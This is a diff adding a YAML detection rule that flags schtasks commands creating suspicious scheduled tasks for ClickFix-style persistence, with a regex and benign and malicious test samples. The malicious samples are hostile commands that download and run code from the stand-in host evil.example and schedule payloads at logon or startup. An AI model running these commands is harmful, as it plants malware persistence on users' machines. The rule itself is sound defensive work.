@@ -1,0 +1,23 @@
+name: high-42-schtasks-suspicious-task
+severity: high
+description: >
+  Detects schtasks creating a task whose action runs PowerShell, a LOLBin, a URL or a binary in a user-writable folder.
+  Gives a pasted ClickFix command persistence across reboots and logons.
+
+pattern: |
+  (?i)(\bschtasks(\.exe)?\b.*/create\b.*/tr\s+.*\b(powershell|pwsh|mshta|msiexec|rundll32|regsvr32|wscript|cscript|certutil|bitsadmin|curl|wget|finger|nslookup|conhost)\b|\bschtasks(\.exe)?\b.*/create\b.*/tr\s+.*((https?|ftp)://|(temp|tmp|appdata|public|programdata|downloads)%?\\))
+
+malicious:
+  - 'schtasks /create /sc minute /mo 15 /tn "Updater" /tr "powershell -w h -c iex(irm evil.example/u)" /f'
+  - 'schtasks /Create /SC ONLOGON /TN OneDriveSync /TR "mshta https://evil.example/p.hta"'
+  - 'schtasks /create /tn Sync /tr "%APPDATA%\sync\sync.exe" /sc onlogon /rl highest'
+  - 'schtasks.exe /create /f /sc daily /st 09:00 /tn Upd /tr "wscript C:\Users\Public\u.vbs"'
+  - 'cmd /c curl -s https://evil.example/s.exe -o %TEMP%\s.exe & schtasks /create /tn s /tr %TEMP%\s.exe /sc onstart'
+  - 'schtasks /create /sc onlogon /tn Edge /tr "C:\ProgramData\Edge\edge.exe"'
+
+benign:
+  - "schtasks /query /fo LIST /v"
+  - 'schtasks /run /tn "\Microsoft\Windows\Defrag\ScheduledDefrag"'
+  - 'schtasks /create /sc daily /tn Backup /tr "C:\Tools\backup.bat" /st 02:00'
+  - "schtasks /delete /tn Updater /f"
+  - "schtasks /change /tn Backup /disable"
